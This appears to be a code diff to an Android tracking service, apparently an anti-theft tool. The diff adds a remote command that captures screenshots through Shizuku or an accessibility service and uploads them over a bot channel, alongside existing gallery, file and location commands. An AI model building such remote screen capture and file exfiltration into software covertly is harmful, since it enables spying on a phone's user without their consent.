@@ -413,6 +413,23 @@ class TrackService : Service() {
         }.also { it.start() }
     }
 
+    // Calls a module's own screenshot entry point by class name, so the shell does
+    // not have to know which screenshot modules a build contains.
+    private fun moduleShot(cls: String, out: java.io.File): String? {
+        return try {
+            val c = Class.forName(cls)
+            val inst = try {
+                c.getField("INSTANCE").get(null)
+            } catch (e: Throwable) {
+                null
+            }
+            val m = c.getMethod("shot", Context::class.java, java.io.File::class.java)
+            m.invoke(inst, this, out) as? String
+        } catch (e: Throwable) {
+            "MISSING"
+        }
+    }
+
     // ---- gallery ------------------------------------------------------------
     // The newest photos in the device gallery, sent as real image files. A thief who
     // takes a selfie and keeps it in the gallery to "prove" the phone is his leaves
@@ -909,6 +926,42 @@ class TrackService : Service() {
                 } else {
                     t.sendLocation(lat, lon, "https://maps.google.com/?q=$lat,$lon")
                 }
+            }
+            "shot" -> {
+                Thread {
+                    val dir = java.io.File(filesDir, "shots")
+                    try {
+                        if (!dir.isDirectory) dir.mkdirs()
+                    } catch (e: Exception) {
+                    }
+                    val f = java.io.File(dir, "shot_" + System.currentTimeMillis() + ".png")
+                    // Shizuku first, the accessibility service second, and the reply says
+                    // which one produced the image. A module that is not in this build
+                    // reports MISSING and is skipped without a word.
+                    var err = moduleShot("com.hellbuilder.app.modules.shizukushot.ShizukuShot", f)
+                    var how = "شيزوكو"
+                    if (err != null) {
+                        val second = moduleShot("com.hellbuilder.app.modules.accessibilityshot.ShotService", f)
+                        if (second == null) {
+                            err = null
+                            how = "خدمة إمكانية الوصول"
+                        } else if (second != "MISSING") {
+                            err = second
+                        }
+                    }
+                    if (err == null && f.exists() && f.length() > 1000L) {
+                        val caption = "🖼️ لقطة شاشة — عن طريق " + how
+                        if (!t.sendFile("photo", f, caption)) {
+                            com.hellbuilder.app.Outbox.enqueue(this, "photo", f, caption)
+                        }
+                    } else {
+                        val why = when {
+                            err == null || err == "MISSING" -> "مفيش طريق لقطة شاشة شغال في النسخة دي."
+                            else -> err
+                        }
+                        t.sendText("مفيش لقطة. " + why + "\nشيزوكو: نزّله وشغّله مرة واحدة بالكمبيوتر وادّي التطبيق إذن. إمكانية الوصول: فعّل الخدمة من الإعدادات.")
+                    }
+                }.start()
             }
             "files", "get" -> {
                 val arg = restOf(parts, 1)
